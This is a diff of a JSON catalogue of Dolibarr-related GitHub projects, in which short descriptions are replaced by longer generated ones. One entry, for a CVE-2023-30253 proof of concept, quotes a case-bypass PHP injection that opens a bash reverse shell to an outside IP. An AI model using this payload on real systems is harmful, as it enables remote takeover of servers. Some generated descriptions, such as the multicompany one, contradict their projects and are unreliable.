       "name": "Dolibarr-KSeF-Module",
       "fullName": "InPoint-Automation/Dolibarr-KSeF-Module",
@@ -667,12 +677,12 @@
       "stars": 16,
       "author": "InPoint-Automation",
       "avatar": "https://avatars.githubusercontent.com/u/247369919?v=4",
-      "desc": "Complete KSeF (Krajowy System e-Faktur) e-invoicing integration for Dolibarr - FA(3) submission, corrections, incoming import, multicurrency. AGPLv3+.",
+      "desc": "InPoint-Automation/Dolibarr-KSeF-Module is a free, open-source extension that connects Dolibarr ERP directly to Poland’s KSeF e-invoicing system, enabling FA(3) XML generation, signing, submission, correction, multicurrency handling, and import of incoming invoices without third-party fees.",
       "demo": "https://inpointautomation.com/content/ksef-integration-module-for-dolibarr/",
       "repoUrl": "https://github.com/InPoint-Automation/Dolibarr-KSeF-Module",
       "long1": "Complete KSeF (Krajowy System e-Faktur) e-invoicing integration for Dolibarr - FA(3) submission, corrections, incoming import, multicurrency. AGPLv3+. Maintained by InPoint-Automation on GitHub, where it has earned 16 stars from the community.",
       "long2": "It's actively developed around dolibarr, e-invoicing, fa3, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nDolibarr-KSeF-Module is a free and open-source extension that connects the Polish national e-invoicing system, KSeF (Krajowy System e-Faktur), directly to Dolibarr. It allows businesses using Dolibarr to issue compliant electronic invoices without relying on third-party services or subscription fees. The module was created by InPoint Automation for internal use and is now shared with the community to help other companies meet KSeF requirements efficiently.\n\n# Key Features\n- **Direct API integration** – Dolibarr talks straight to the official KSeF API, eliminating middlemen.\n- **Full invoice support** – Generate FA(3) XML from standard, correction, foreign-currency (with NBP rates), advance payment, and offline invoices.\n- **Selective submission** – Exclude B2C customers that do not need KSeF invoices.\n- **Incoming invoice sync** – Pull supplier invoices from KSeF, view details, and import them into Dolibarr with automatic matching by NIP or EU VAT ID and product reference, supplier reference, or barcode.\n- **QR codes & UPO downloads** – Embed QR codes on native Dolibarr PDFs and KSeF-style PDFs; download UPO files.\n- **Authentication options** – Support both token and certificate authentication for secure communication.\n- **Automation** – Scheduled cron jobs check submission status, sync incoming invoices, and perform routine tasks.\n- **REST API endpoints** – Trigger module actions from external software or custom automations.\n\n# Ecosystem and Community\nThe project includes comprehensive documentation:\n- *Getting Started* – prerequisites, installation, configuration.\n- *Sending Invoices* – submitting to KSeF and handling variations.\n- *Receiving & Importing Invoices* – syncing and batch import.\n- *Automation & Extra Features* – scheduled jobs, status checks, REST API usage.\n- *Troubleshooting* – common issues, error diagnosis, support resources.\n\nA video walkthrough by Wasz Informatyk demonstrates installation and setup from a user’s perspective. The module is released under an open-source license (not specified in the source) and can be downloaded from its GitHub repository.",
       "stack": [
         "PHP",
         "Dolibarr",
@@ -734,71 +744,6 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
-      "slug": "adherentsplus",
-      "name": "adherentsplus",
-      "fullName": "ptibogxiv/adherentsplus",
-      "category": "Dashboards",
-      "stars": 16,
-      "author": "ptibogxiv",
-      "avatar": "https://avatars.githubusercontent.com/u/3135833?u=a4757fb33fc6cc1b170d7edecb2c3d31e4b765d5&v=4",
-      "desc": "New adherent module for Dolibarr, comptible with my module Doliconnect for Wordpress/Dolibarr sync",
-      "demo": "https://www.ptibogxiv.net",
-      "repoUrl": "https://github.com/ptibogxiv/adherentsplus",
-      "long1": "New adherent module for Dolibarr, comptible with my module Doliconnect for Wordpress/Dolibarr sync. Maintained by ptibogxiv on GitHub, where it has earned 16 stars from the community.",
-      "long2": "It's actively developed around dolibarr, erp, membership, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
-      "stack": [
-        "PHP",
-        "Dolibarr",
-        "Erp",
-        "Membership",
-        "Crm"
-      ],
-      "updated": "2 months ago",
-      "pushedAt": "2026-10-04T12:21:12-06:00",
-      "license": "GPL-3.0",
-      "langs": [
-        {
-          "name": "PHP",
-          "pct": 100,
-          "size": 0
-        }
-      ],
-      "versions": [
-        {
-          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/19.0.2",
-          "name": "19.0.2"
-        },
-        {
-          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/18.0.3",
-          "name": "18.0.3"
-        },
-        {
-          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/18.0.1",
-          "name": "18.0.1"
-        },
-        {
-          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/18.0.0",
-          "name": "18.0.0"
-        },
-        {
-          "url": "https://github.com/ptibogxiv/adherentsplus/releases/tag/17.0.3",
-          "name": "17.0.3"
-        }
-      ],
-      "topics": [
-        "dolibarr",
-        "erp",
-        "membership",
-        "crm",
-        "subscription"
-      ],
-      "forks": 8,
-      "issues": 8,
-      "watchers": 8,
-      "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
       "slug": "dolibarr-removeconf",
       "name": "Dolibarr_removeconf",
       "fullName": "ksar-ksar/Dolibarr_removeconf",
@@ -806,12 +751,12 @@
       "stars": 12,
       "author": "ksar-ksar",
       "avatar": "https://avatars.githubusercontent.com/u/35605507?u=5b38ad4511f26df9ba5e57eec9298891625f555c&v=4",
-      "desc": "Module to remove the confirmation pop-up for Dolibarr > V9.0",
+      "desc": "ksar-ksar/Dolibarr_removeconf is a PHP module for Dolibarr ERP/CRM that allows administrators to disable specific confirmation pop-ups for selected users via the Remove confirmation pop-up permission.",
       "demo": null,
       "repoUrl": "https://github.com/ksar-ksar/Dolibarr_removeconf",
       "long1": "Module to remove the confirmation pop-up for Dolibarr > V9.0. Maintained by ksar-ksar on GitHub, where it has earned 12 stars from the community.",
       "long2": "It's actively developed around dolibarr, remove, popup, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nDolibarr_removeconf is a PHP module that removes unwanted confirmation pop-ups for selected users in Dolibarr ERP CRM versions above 9.0. It allows administrators to disable specific confirmation dialogs through the user permissions panel, where the “Remove confirmation pop-up” option can be enabled. The module is distributed as a ZIP file or via Git and integrates directly into the Dolibarr modules system.\n\n# Key Features\n- **Selective pop-up removal** – Administrators can choose which confirmation dialogs to disable for individual users.\n- **Permission-based control** – Activation occurs in the user permissions under “Remove confirmation pop-up”.\n- **Easy installation** – Deploy by uploading the ZIP file through *Home → Setup → Modules → Deploy external module* or clone the repository into the custom folder and enable it from the modules list.\n- **Multilingual support** – Translation files can be added manually in the `langs` directory.\n\n# Ecosystem and Community\nThe project is released under the GPLv3 license, allowing free redistribution and modification. Documentation is provided within the repository, including screenshots (`img/removeconf.png`) and a brief installation guide. The module’s source code resides on GitHub at `ksar-ksar/Dolibarr_removeconf`, where contributors can view the commit history and download releases. No additional plugins or external dependencies are required beyond Dolibarr itself.",
       "stack": [
         "PHP",
         "Dolibarr",
@@ -868,12 +813,12 @@
       "stars": 11,
       "author": "ptibogxiv",
       "avatar": "https://avatars.githubusercontent.com/u/3135833?u=a4757fb33fc6cc1b170d7edecb2c3d31e4b765d5&v=4",
-      "desc": "Sync Dolibarr with Wordpress via Doliconnect",
+      "desc": "Doliconnect synchronizes a Dolibarr ERP/CRM with a WordPress site, keeping user and client data up to date in real time while loading only essential information into WordPress; other details are fetched on demand via REST API.",
       "demo": "https://www.ptibogxiv.net",
       "repoUrl": "https://github.com/ptibogxiv/doliconnector",
       "long1": "Sync Dolibarr with Wordpress via Doliconnect. Maintained by ptibogxiv on GitHub, where it has earned 11 stars from the community.",
       "long2": "It's actively developed around php, erp, wordpress, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nDoliconnector is a WordPress plugin that connects your site to an ERP/CRM system in real time. It synchronizes essential client data between WordPress users and the external system, keeping the WordPress front-end lightweight while enabling full account management on the backend. The plugin retrieves additional information through REST APIs without storing it locally, except for temporary caching.\n\n# Key Features\n- **Real-time synchronization** of user accounts, memberships, orders, and invoicing between WordPress and the ERP/CRM.\n- **Lightweight integration**: only critical data is mirrored to WordPress; other details are fetched on demand via REST endpoints.\n- **REST API access** for advanced queries, allowing developers to pull additional information without affecting site performance.\n- **Cache-controlled temporary storage** ensures quick responses while preventing unnecessary database growth.\n- **WordPress user ↔ ERP tier mapping**: users in WordPress correspond to tiers and members in the ERP system, maintaining consistent identity across platforms.",
       "stack": [
         "Php",
         "Erp",
@@ -936,12 +881,12 @@
       "stars": 9,
       "author": "dollarboysushil",
       "avatar": "https://avatars.githubusercontent.com/u/48991715?u=b5b4c1abf43a39c7d683416246da5d8d3c8f2a31&v=4",
-      "desc": "In Dolibarr 17.0.0 with the CMS Website plugin (core) enabled, an authenticated attacker can obtain remote command execution via php code injection bypassing the application restrictions.",
+      "desc": "This Python script demonstrates how an authenticated user can exploit Dolibarr 17.0.0’s CMS Website plugin to inject PHP code by capitalizing the word “php”, bypassing filters and achieving remote command execution.",
       "demo": null,
       "repoUrl": "https://github.com/dollarboysushil/Dolibarr-17.0.0-Exploit-CVE-2023-30253",
       "long1": "In Dolibarr 17.0.0 with the CMS Website plugin (core) enabled, an authenticated attacker can obtain remote command execution via php code injection bypassing the application restrictions. Maintained by dollarboysushil on GitHub, where it has earned 9 stars from the community.",
       "long2": "It's actively developed around cve-2023-30253, dolibarr, dolibarr-exploit, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nDolibarr-17.0.0-Exploit-CVE-2023-30253 is a proof-of-concept script that demonstrates how an authenticated user can achieve remote code execution in Dolibarr 17.0.0 when the CMS Website plugin is enabled. The exploit targets a case-sensitive filter bypass, allowing PHP code to be injected into website pages and executed on the server. It provides a step-by-step guide for creating a reverse shell using a simple Python helper script.\n\n# Key Features\n- **Case-sensitive filter bypass** – modifies the word “php” to “pHp” to evade input sanitization.\n- **Reverse shell generation** – injects `<?pHp exec(\"/bin/bash -c 'bash -i > /dev/tcp/10.10.14.101/1010 0>&1'\"); ?>` into a website page.\n- **Python automation script** – automates the injection process and opens a netcat listener for the reverse shell.\n- **Detailed screenshots** – visual walkthrough of each step from login to successful shell acquisition.\n- **Reference links** – includes official CVE advisory and Dolibarr repository URLs.\n\n# Use Cases\n- **Security testing** – validates the presence of CVE-2023-30253 in a Dolibarr 17.0.0 installation with CMS enabled.\n- **Educational demonstration** – shows how case manipulation can bypass PHP input filters in web applications.\n- **Reverse shell setup** – provides a ready-to-use payload for penetration testers needing an immediate command line on the target host.",
       "stack": [
         "Python",
         "Cve 2023 30253",
@@ -976,12 +921,12 @@
       "stars": 9,
       "author": "bohdanpotuzhnyi",
       "avatar": "https://avatars.githubusercontent.com/u/72936384?v=4",
-      "desc": "TalerBarr is a Dolibarr ERP & CRM module that bridges your catalogue with the GNU Taler payment ecosystem.",
+      "desc": "TalerBarr is a Dolibarr ERP & CRM module that syncs catalogues and orders with the GNU Taler payment ecosystem, adding a LibEuFin-based SEPA connector for bank integration.",
       "demo": "https://talerbarr.potuzhnyi.com/",
       "repoUrl": "https://github.com/bohdanpotuzhnyi/talerbarr",
       "long1": "TalerBarr is a Dolibarr ERP & CRM module that bridges your catalogue with the GNU Taler payment ecosystem. Maintained by bohdanpotuzhnyi on GitHub, where it has earned 9 stars from the community.",
       "long2": "It's actively developed around dolibarr, erp, freesoftware, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nTalerBarr is a GNU Taler payment integration that synchronises order data between a merchant backend and the GNU Taler system. It provides a simple LibEuFin-based SEPA connector for bank account interactions, enabling merchants to accept Taler payments while keeping their financial records up to date. The module is designed for PHP 8.0+ environments and works with Dolibarr ERP & CRM version 22 or newer.\n\n# Key Features\n- **Taler payment support** – Accepts Taler transactions through a GNU Taler Merchant backend (v1.0.0+).  \n- **Data synchronization** – Automatically syncs order data after creation, after payment, and during refunds.  \n- **Payment reconciliation** – Daily re-check cron jobs keep the merchant’s records consistent with Taler settlements.  \n- **LibEuFin SEPA connector** – Provides a bank-account module that handles SEPA payments using the LibEuFin standard.  \n- **Easy installation** – Deploy via Dolibarr GUI (zip) or Git clone into the custom directory, then enable and configure from the module page.  \n- **Migration support** – New releases trigger automatic database schema migrations when the module is updated.  \n- **Open-source licensing** – Distributed under the GNU Affero General Public License v3.0 or later.\n\n# Ecosystem and Community\nTalerBarr includes comprehensive documentation hosted at docs.talerbarr.potuzhnyi.com, with tutorials available through tutorials.taler.net/merchant/talerbarr/index. The source code is maintained on GitHub (github.com/bohdanpotuzhnyi/talerbarr) and the LibEuFin connector is also open-source (github.com/bohdanpotuzhnyi/dolibarr-libeufinconnector). Issues, feature requests, and bug reports are managed via GitHub Issues. The project receives funding support from NLnet through the NGI Taler program.",
       "stack": [
         "PHP",
         "Dolibarr",
@@ -1053,12 +998,12 @@
       "stars": 9,
       "author": "hregis",
       "avatar": "https://avatars.githubusercontent.com/u/454387?u=616fca2f00d5c7a6bc0bdde058376bd20cb02881&v=4",
-      "desc": "Dolibarr optimized for Multicompany",
+      "desc": "hregis/dolibarr_multicompany is an open-source extension that enables Dolibarr ERP/CRM to manage multiple companies from a single instance, providing shared data access and isolated company settings.",
       "demo": "https://www.inodbox.com",
       "repoUrl": "https://github.com/hregis/dolibarr_multicompany",
       "long1": "Dolibarr optimized for Multicompany. Maintained by hregis on GitHub, where it has earned 9 stars from the community.",
       "long2": "It's actively developed around dolibarr, dolibarr-erp, multicompany, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\ndolibarr_multicompany is a SaaS hosting solution that delivers secure, ready-to-use Dolibarr ERP/CRM environments for businesses needing multi-company management. The platform offers pre-configured servers, automated backups, and a suite of add-ons such as SSL certificates, two-factor authentication, cloud storage integration, PayPal payment processing, and milestone tracking. It targets companies that want to outsource their ERP infrastructure while retaining full control over data and functionality.\n\n# Key Features\n- **Multi-company support** – 360 € HT for the multi-company module, enabling a single Dolibarr instance to manage several legal entities.\n- **Secure authentication** – Two-factor authentication (140 € HT) protects user accounts against unauthorized access.\n- **SSL certificates** – 100 € HT per certificate, ensuring encrypted web traffic and compliance with security standards.\n- **Cloud storage integration** – D-Cloud services (160 € HT) connect Dolibarr to external storage providers such as Dropbox or other cloud platforms.\n- **PayPal integration** – 150 € HT for PayPal modules that allow online payments directly within Dolibarr.\n- **Milestone management** – 150 € HT for milestone tracking, useful for project and contract management.\n- **Automated backups** – Daily MariaDB snapshots with optional hourly schedules; backup retention up to 15 days or longer in higher tiers.\n- **SSH/SFTP access** – Secure shell connectivity for advanced users who need direct server interaction.\n- **PhpMyAdmin access** – Web-based database administration tool included in the hosting package.\n- **Anti-virus protection** – Built-in malware scanning for uploaded files and attachments.\n- **Domain management** – Option to register or point a custom domain to the Dolibarr instance.\n- **Software updates** – Automatic application of Dolibarr core upgrades and security patches.\n- **Support tiers** – First-level assistance, configuration help, and migration support available as part of the service.\n\n# Ecosystem and Community\nThe hosting platform integrates with several external services:\n- **Cloud providers**: Dropbox, other D-Cloud compatible storage solutions.\n- **Payment processors**: PayPal for online transactions.\n- **Security tools**: Two-factor authentication mechanisms and SSL certificates from recognized authorities.\nDocumentation is available through the provider’s website, detailing configuration steps for each add-on. Support channels include email assistance and a dedicated help desk for migration and setup queries.\n\n# Use Cases\nBusinesses that require a turnkey Dolibarr ERP/CRM environment without managing physical servers can benefit from this solution. The multi-company feature allows firms with multiple subsidiaries or branches to maintain separate financial records while sharing common data such as customers, products, and suppliers. Companies needing secure online payment processing can integrate PayPal modules, while those that rely on cloud storage for documents can connect D-Cloud services. The inclusion of automated backups and SSL certificates addresses compliance and disaster recovery needs for organizations in regulated industries or with strict data protection requirements.",
       "stack": [
         "PHP",
         "Dolibarr",
@@ -1109,79 +1054,6 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
-      "slug": "dolidock",
-      "name": "dolidock",
-      "fullName": "ismogroup/dolidock",
-      "category": "DevTools",
-      "stars": 8,
-      "author": "ismogroup",
-      "avatar": "https://avatars.githubusercontent.com/u/122733895?u=828df0d1cb37d72deedb4d1d7cccc2fa9c06e382&v=4",
-      "desc": "our Dolibarr k8s install",
-      "demo": null,
-      "repoUrl": "https://github.com/ismogroup/dolidock",
-      "long1": "our Dolibarr k8s install. Maintained by ismogroup on GitHub, where it has earned 8 stars from the community.",
-      "long2": "It's actively developed around docker, dolibarr, kubernetes, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
-      "stack": [
-        "Shell",
-        "Docker",
-        "Dolibarr",
-        "Kubernetes",
-        "Okteto"
-      ],
-      "updated": "6 weeks ago",
-      "pushedAt": "2026-10-22T09:10:38-06:00",
-      "license": "GPL-3.0",
-      "langs": [
-        {
-          "name": "Shell",
-          "pct": 72,
-          "size": 0
-        },
-        {
-          "name": "Perl",
-          "pct": 17,
-          "size": 0
-        },
-        {
-          "name": "Dockerfile",
-          "pct": 11,
-          "size": 0
-        }
-      ],
-      "versions": [
-        {
-          "url": "https://github.com/ismogroup/dolidock/releases/tag/24.0.2.1",
-          "name": "24.0.2.1"
-        },
-        {
-          "url": "https://github.com/ismogroup/dolidock/releases/tag/24.0.2.0",
-          "name": "24.0.2.0"
-        },
-        {
-          "url": "https://github.com/ismogroup/dolidock/releases/tag/22.0.5.0",
-          "name": "22.0.5.0"
-        },
-        {
-          "url": "https://github.com/ismogroup/dolidock/releases/tag/22.0.4.1",
-          "name": "22.0.4.1"
-        },
-        {
-          "url": "https://github.com/ismogroup/dolidock/releases/tag/22.0.4.0",
-          "name": "22.0.4.0"
-        }
-      ],
-      "topics": [
-        "docker",
-        "dolibarr",
-        "kubernetes",
-        "okteto"
-      ],
-      "forks": 2,
-      "watchers": 1,
-      "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
       "slug": "doliwpshop",
       "name": "doliwpshop",
       "fullName": "Eoxia/doliwpshop",
@@ -1189,18 +1061,18 @@
       "stars": 8,
       "author": "Eoxia",
       "avatar": "https://avatars.githubusercontent.com/u/3227847?v=4",
-      "desc": "Module de connexion entre WPShop et Dolibarr",
+      "desc": "WPShop is a free WordPress plugin that connects an e-commerce store to Dolibarr ERP, synchronizing products, customers, orders, invoices and quotes via a native API for seamless management.",
       "demo": "https://www.wpshop.fr",
       "repoUrl": "https://github.com/Eoxia/doliwpshop",
       "long1": "Module de connexion entre WPShop et Dolibarr. Maintained by Eoxia on GitHub, where it has earned 8 stars from the community.",
       "long2": "It's actively developed around dolibarr, dolibarr-module, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nWPShop is a WordPress plugin that turns a standard site into an e-commerce store synchronized natively with the Dolibarr ERP system. The plugin connects through the Dolibarr API, eliminating duplicate data entry and ensuring real-time updates for products, customers, orders, invoices, and quotes. Designed for French businesses, WPShop is free under the GPL V3 license and fully open source.\n\n# Key Features\n- **Native Dolibarr integration** – Syncs products, clients, orders, invoices, and quotes directly via API.  \n- **Zero duplication** – Eliminates manual imports or CSV exports; changes in either system reflect instantly.  \n- **French-focused e-commerce** – Built to comply with local regulations, including RGPD handling through the ERP.  \n- **Simple installation and configuration** – One-click plugin setup with intuitive settings for API credentials.  \n- **Open source and community driven** – Source code available on GitHub; contributions welcome under GPL V3.  \n- **Future compatibility plans** – Upcoming versions will support Odoo, while the current release focuses on Dolibarr.\n\n# Ecosystem and Community\nWPShop is distributed as a WordPress plugin and can be installed via the WordPress admin interface or by uploading the ZIP file. The full source repository hosts documentation, installation guides, and API usage examples. Users can access community support through the GitHub issues page and contact the Eoxia team for custom ERP integrations beyond Dolibarr.\n\n# Use Cases\n- **Small French retailers** looking to manage inventory and sales from a single WordPress front-end while keeping accounting in Dolibarr.  \n- **Businesses needing GDPR compliance** without handling legal aspects directly; the ERP manages data protection requirements.  \n- **Companies that want instant order processing**—orders placed on WordPress automatically create invoices or quotes in Dolibarr, reducing manual work and errors.",
       "stack": [
         "PHP",
         "Dolibarr",
         "Dolibarr Module"
       ],
-      "updated": "1 week ago",
+      "updated": "2 weeks ago",
       "pushedAt": "2026-11-24T10:25:36-06:00",
       "license": "GPL-3.0",
       "langs": [
@@ -1254,18 +1126,18 @@
       "stars": 8,
       "author": "codeccoop",
       "avatar": "https://avatars.githubusercontent.com/u/100711814?v=4",
-      "desc": "Auto Veri*Factu es un módulo de Dolibarr sencillo que permite generar registros de facturación según el sistema Veri*Factu",
+      "desc": "Auto Veri*Factu is a lightweight Dolibarr module that automatically generates and validates invoices according to the Veri*Factu system, sending signed XML to its endpoints, recording immutable copies, and adding QR codes to PDF outputs.",
       "demo": null,
       "repoUrl": "https://github.com/codeccoop/autoverifactu",
       "long1": "Auto Veri*Factu es un módulo de Dolibarr sencillo que permite generar registros de facturación según el sistema Veri*Factu. Maintained by codeccoop on GitHub, where it has earned 8 stars from the community.",
       "long2": "It's actively developed around dolibarr, verifactu, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\n\nAuto-Veri*Factu is a lightweight PHP module that automates the creation of billing records in compliance with Spain’s Veri*Factu system. Designed for accounting and invoicing applications, it blocks editing of validated invoices, sends XML documents to Veri*Factu endpoints with a digital signature, and stores an immutable copy of each invoice. The module also adds a QR code to PDF invoices and requires the **Archivos Inalterables** module to log creation and validation events, providing a backup for data integrity checks.\n\nThe module is built for PHP ≥ 8.2 and Dolibarr ≥ 20.0 environments. It is distributed under the GPL license, allowing free reuse, modification, and redistribution while ensuring that users can sign an auto-declaration responsible before activation. Auto-Veri*Factu is currently in a testing phase; production use is not recommended until further validation.\n\n# Key Features\n\n- **Invoice immutability** – Once validated, invoices cannot be edited, preserving the integrity of fiscal records.\n- **Automated Veri*Factu submission** – Validation triggers automatic transmission to Veri*Factu endpoints with the required digital fingerprint.\n- **Immutable storage** – The module stores an unaltered XML copy and the immutable signature hash for audit purposes.\n- **QR code generation** – Adds a QR code to PDF invoices, meeting current regulatory requirements.\n- **Archivos Inalterables integration** – Requires the Archivos Inalterables module to log creation and validation events, creating a reliable audit trail.\n- **Auto-declaration responsible** – Provides an interface for users to sign their own declaration responsible, enabling module activation without external legal documentation.\n- **Test mode support** – Allows sending invoices to the AEAT test environment, preventing unintended fiscal obligations during development.\n- **Strict configuration prerequisites** – Activation requires a valid company name and NIF, a PKCS#12 certificate with password, a signed declaration responsible, tax type selection, and the Archivos Inalterables module enabled.\n\nThese features collectively ensure that invoicing workflows comply with Spanish electronic billing regulations while maintaining data integrity and auditability.",
       "stack": [
         "PHP",
         "Dolibarr",
         "Verifactu"
       ],
-      "updated": "4 weeks ago",
+      "updated": "5 weeks ago",
       "pushedAt": "2026-11-03T05:54:08-06:00",
       "license": "GPL-3.0",
       "langs": [
@@ -1307,70 +1179,6 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
-      "slug": "laravel-dolibarr",
-      "name": "laravel-dolibarr",
-      "fullName": "rycks/laravel-dolibarr",
-      "category": "Libraries",
-      "stars": 7,
-      "author": "rycks",
-      "avatar": "https://avatars.githubusercontent.com/u/1468823?u=f08efbf11960e24417f7de58fdf7a6e9299b31a6&v=4",
-      "desc": "Access to your Dolibarr objects from Laravel app",
-      "demo": null,
-      "repoUrl": "https://github.com/rycks/laravel-dolibarr",
-      "long1": "Access to your Dolibarr objects from Laravel app. Maintained by rycks on GitHub, where it has earned 7 stars from the community.",
-      "long2": "It's actively developed around dolibarr, laravel, laravel-package, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
-      "stack": [
-        "PHP",
-        "Dolibarr",
-        "Laravel",
-        "Laravel Package",
-        "Dolibarr Erp"
-      ],
-      "updated": "3 years ago",
-      "pushedAt": "2024-05-02T06:48:27-06:00",
-      "license": "LGPL-3.0",
-      "langs": [
-        {
-          "name": "PHP",
-          "pct": 100,
-          "size": 0
-        }
-      ],
-      "versions": [
-        {
-          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.6",
-          "name": "v1.0.6"
-        },
-        {
-          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.5",
-          "name": "v1.0.5"
-        },
-        {
-          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.4",
-          "name": "v1.0.4"
-        },
-        {
-          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.3",
-          "name": "v1.0.3"
-        },
-        {
-          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.2",
-          "name": "v1.0.2"
-        }
-      ],
-      "topics": [
-        "dolibarr",
-        "laravel",
-        "laravel-package",
-        "dolibarr-erp"
-      ],
-      "forks": 2,
-      "issues": 1,
-      "watchers": 1,
-      "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
       "slug": "reedcrm",
       "name": "reedcrm",
       "fullName": "Eoxia/reedcrm",
@@ -1378,18 +1186,18 @@
       "stars": 7,
       "author": "Eoxia",
       "avatar": "https://avatars.githubusercontent.com/u/3227847?v=4",
-      "desc": "simplification de la crm pour Dolibarr",
+      "desc": "ReedCRM is a Dolibarr module that simplifies CRM functionality for users, providing an easy-to-use interface and streamlined customer management within the Dolibarr ERP/CRM platform.",
       "demo": null,
       "repoUrl": "https://github.com/Eoxia/reedcrm",
       "long1": "simplification de la crm pour Dolibarr. Maintained by Eoxia on GitHub, where it has earned 7 stars from the community.",
       "long2": "It's actively developed around dolibarr, dolibarr-module, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nReedCRM is a lightweight CRM module designed to simplify customer relationship management for users who need an easy-to-install solution. The module targets PHP environments running Dolibarr versions 23.0.0 through 24.0.0 and supports Windows, macOS, and Linux operating systems.\n\nThe project is released under the GPLv3 license and relies on the Saturne Framework (version 23.10.0) to provide a consistent backend structure. ReedCRM’s primary goal is to reduce the complexity of CRM tasks within an ERP context while maintaining compatibility with standard Dolibarr modules.\n\n# Key Features\n- **Simplified CRM workflow** – focuses on core customer management functions without unnecessary overhead.\n- **Cross-platform support** – works on Windows, macOS, and Linux servers.\n- **PHP 7.4.33 compatibility** – optimized for PHP environments that meet the minimum requirement.\n- **Dolibarr integration** – compatible with Dolibarr 23.x and 24.x releases; can be installed via the “Deploy/Install external module” menu or by cloning into the `dolibarr/htdocs/custom` directory.\n- **Saturne Framework dependency** – leverages Saturne (module ID 1906) for shared components and UI consistency.\n- **Dual-language interface** – available in French and English, with translation files included.\n\n# Ecosystem and Community\nReedCRM is distributed under the GPLv3 license, ensuring that users can freely modify and redistribute the module. Documentation is hosted on the official Dolibarr Wiki page for ReedCRM, providing installation instructions, configuration details, and troubleshooting tips. Support channels include the Dolibarr forum (https://dolibarr.fr) and direct email contact at technique@eoxia.com. The module’s source code is available on GitHub under the Eoxia organization, with a dedicated project board tracking open issues and feature requests.\n\n# Use Cases\nReedCRM serves organizations that require a straightforward CRM solution without extensive customization. Typical use cases include:\n- Small businesses integrating customer contact management into an existing Dolibarr ERP system.\n- Teams needing quick deployment of basic sales lead tracking within a PHP hosting environment.\n- Users who prefer a bilingual interface and want to avoid complex module configurations.\n\nThese scenarios benefit from ReedCRM’s focus on essential CRM functions, cross-platform operability, and compatibility with the latest Dolibarr releases.",
       "stack": [
         "PHP",
         "Dolibarr",
         "Dolibarr Module"
       ],
-      "updated": "yesterday",
+      "updated": "4 days ago",
       "pushedAt": "2026-12-03T11:26:42-06:00",
       "license": "GPL-3.0",
       "langs": [
@@ -1448,12 +1256,12 @@
       "stars": 7,
       "author": "ksar-ksar",
       "avatar": "https://avatars.githubusercontent.com/u/35605507?u=5b38ad4511f26df9ba5e57eec9298891625f555c&v=4",
-      "desc": "Dolibarr database administration tool based on Adminer",
+      "desc": "Dolibarr_DbAdmin is a PHP module that embeds Adminer to provide an integrated database management interface for Dolibarr ERP/CRM, allowing users to view, edit, export and manage the Dolibarr database directly from the application.",
       "demo": null,
       "repoUrl": "https://github.com/ksar-ksar/Dolibarr_DbAdmin",
       "long1": "Dolibarr database administration tool based on Adminer. Maintained by ksar-ksar on GitHub, where it has earned 7 stars from the community.",
       "long2": "It's actively developed around dolibarr, adminer, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nDolibarr_DbAdmin is a PHP-based database administration tool that lets you view, edit, and export the database of an ERP/CRM system. It is built on Adminer, providing a lightweight web interface for managing tables, running queries, and handling data exports. The module is designed for administrators who need direct access to the underlying database while working within a familiar PHP environment.\n\n# Key Features\n- **Database management** – View table structures, edit rows, delete records, and run custom SQL queries through an intuitive web UI.  \n- **Export capabilities** – Export tables or entire databases in formats such as CSV, SQL, XML, or JSON with a single click.  \n- **Permission control** – Add new user permissions via the module’s permission screen to restrict access to specific database operations.  \n- **Multi-language support** – Adminer ships with 17 embedded languages; additional translations can be added by placing language files in the `langs` directory.  \n- **Easy deployment** – Install as a zip file through the system’s “Deploy external module” interface or clone the repository into the custom modules folder (`$dolibarr_main_document_root_alt/dbadmin`).  \n- **Open-source licensing** – Core code is released under GPLv3, while documentation is licensed under GFDL.\n\n# Ecosystem and Community\nDolibarr_DbAdmin integrates with the ERP/CRM platform through its module system. It relies on Adminer for database interactions and follows the same security model as the host application. The project includes a `COPYING` file for license details and a `README` that documents installation steps, language customization, and deployment options. Community interaction occurs via the repository’s issue tracker, where users can report bugs or request additional translations. The module is compatible with any PHP environment that supports Adminer, making it suitable for both Unix-based and Windows installations.",
       "stack": [
         "PHP",
         "Dolibarr",
@@ -1489,6 +1297,70 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
+      "slug": "laravel-dolibarr",
+      "name": "laravel-dolibarr",
+      "fullName": "rycks/laravel-dolibarr",
+      "category": "Libraries",
+      "stars": 7,
+      "author": "rycks",
